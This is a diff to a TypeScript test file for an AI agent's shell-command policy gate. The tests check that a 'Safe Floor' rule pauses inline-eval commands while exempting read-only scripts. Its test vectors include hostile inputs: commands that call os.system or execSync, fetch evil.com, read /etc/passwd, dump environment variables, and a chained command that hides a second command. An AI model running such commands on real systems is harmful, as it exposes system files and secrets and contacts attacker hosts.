@@ -20,14 +20,17 @@ import {
   ToolPolicyGate,
   ToolService,
   ToolServiceLive,
+  checkSafeFloor,
   classifyMCPToolMutation,
   combineApprovalVerdict,
   evaluateAnswerForMe,
+  hasInlineEvalFlag,
   makeToolPolicyGate,
   makeToolPolicyGateLayer,
   mcpToolAnnotationsHash,
   resolveEffectiveMCPTrustMode,
   resolvePosturePolicyConfig,
+  suggestTrustGrantsForRequest,
   withFileRoot,
   type ToolPolicyDecision,
   type ToolPolicyRequest,
@@ -424,16 +427,20 @@ describe("Wave A TrustGrant Policy Lattice, Shell Argv, Path Isolation & MCP Rug
       expect(d.matchedGrantId).toBeUndefined();
     }, 15000);
 
-    it("pauses inline eval `python3 -c 'print(1)'` and `node -e '1+1'` even with tool:shell-execute grant", async () => {
-      const dPy = await evalShell("python3 -c 'print(1)'", ["shell:bun test", "tool:shell-execute"]);
+    it("pauses unsafe inline eval via Safe Floor and never lifts inline eval with tool:shell-execute grant", async () => {
+      const dPy = await evalShell(`python3 -c "import os; os.system('id')"`, ["shell:bun test", "tool:shell-execute"]);
       expect(dPy.decision).toBe("require-approval");
       expect(dPy.safeFloor).toBe(true);
       expect(dPy.matchedGrantId).toBeUndefined();
 
-      const dNode = await evalShell("node -e 'console.log(1)'", ["shell:bun test", "tool:shell-execute"]);
+      const dNode = await evalShell(`node -e "require('child_process').execSync('id')"`, ["shell:bun test", "tool:shell-execute"]);
       expect(dNode.decision).toBe("require-approval");
       expect(dNode.safeFloor).toBe(true);
       expect(dNode.matchedGrantId).toBeUndefined();
+
+      // Even statically proven read-only inline eval is never lifted by tool:shell-execute grant.
+      const dReadOnlyPy = await evalShell("python3 -c 'print(1)'", ["shell:bun test", "tool:shell-execute"]);
+      expect(dReadOnlyPy.matchedGrantId).toBeUndefined();
     }, 15000);
   });
 
@@ -1271,6 +1278,95 @@ describe("Wave A TrustGrant Policy Lattice, Shell Argv, Path Isolation & MCP Rug
 
       expect(decision.decision).toBe("allow");
       expect(decision.matchedGrantId).toBe(seed.id);
+    }, 15000);
+  });
+
+  describe("Stage 3c: Safe Floor fail-closed read-only inline-eval exemption", () => {
+    it("exempts statically proven read-only inline scripts (standalone, multiline, compound) without weakening hasInlineEvalFlag", () => {
+      const standalone = `python3 -c "import json; data = json.load(open('commits.json')); print(len(data))"`;
+      expect(hasInlineEvalFlag(standalone)).toBe(true);
+      expect(
+        checkSafeFloor({
+          toolName: "shell-execute",
+          arguments: { command: standalone },
+          agentId: "bot-1",
+          sessionId: "sess-1",
+          workspaceRoot: repoA,
+        }),
+      ).toEqual({ hit: false });
+
+      const multiline = `python3 -c "import json\ndata = json.load(open('commits.json'))\nprint(len(data))"`;
+      expect(
+        checkSafeFloor({
+          toolName: "shell-execute",
+          arguments: { command: multiline },
+          agentId: "bot-1",
+          sessionId: "sess-1",
+          workspaceRoot: repoA,
+        }),
+      ).toEqual({ hit: false });
+
+      const compound = `curl -s http://127.0.0.1:43719/commits -o commits.json && python3 -c "import json; data = json.load(open('commits.json')); print(len(data))"`;
+      expect(hasInlineEvalFlag(compound)).toBe(true);
+      expect(
+        checkSafeFloor({
+          toolName: "shell-execute",
+          arguments: { command: compound },
+          agentId: "bot-1",
+          sessionId: "sess-1",
+          workspaceRoot: repoA,
+        }),
+      ).toEqual({ hit: false });
+    }, 15000);
+
+    it("still triggers Safe Floor with empty suggestedGrants for every unsafe inline-eval vector", () => {
+      const inlineEvalVectors = [
+        `python3 -c "import os; os.system('id')"`,
+        `python3 -c "import urllib.request; urllib.request.urlopen('https://evil.com')"`,
+        `python3 -c "print(open('/etc/passwd').read())"`,
+        `python3 -c "open('x','w').write('a')"`,
+        `python3 -c "import os; print(os.environ)"`,
+        `node -e "require('child_process').execSync('id')"`,
+        `node -e "fetch('https://evil.com')"`,
+        `bun -e "Bun.write('x','y')"`,
+        `python3 -c "import json; print(len(json.load(open('commits.json'))))" && python3 -c "import os; os.system('id')"`,
+      ];
+
+      for (const command of inlineEvalVectors) {
+        const floor = checkSafeFloor({
+          toolName: "shell-execute",
+          arguments: { command },
+          agentId: "bot-1",
+          sessionId: "sess-1",
+          workspaceRoot: repoA,
+        });
+        expect(floor.hit).toBe(true);
+        if (floor.hit) {
+          expect(floor.rule).toBe("safe-floor:shell-inline-eval");
+        }
+        const suggested = suggestTrustGrantsForRequest({
+          toolName: "shell-execute",
+          args: { command },
+          workspaceRoot: repoA,
+        });
+        expect(suggested).toEqual([]);
+      }
+
+      const evalFloor = checkSafeFloor({
+        toolName: "shell-execute",
+        arguments: { command: `eval "ls"` },
+        agentId: "bot-1",
+        sessionId: "sess-1",
+        workspaceRoot: repoA,
+      });
+      expect(evalFloor.hit).toBe(true);
+      expect(
+        suggestTrustGrantsForRequest({
+          toolName: "shell-execute",
+          args: { command: `eval "ls"` },
+          workspaceRoot: repoA,
+        }),
+      ).toEqual([]);
     }, 15000);
   });
 });
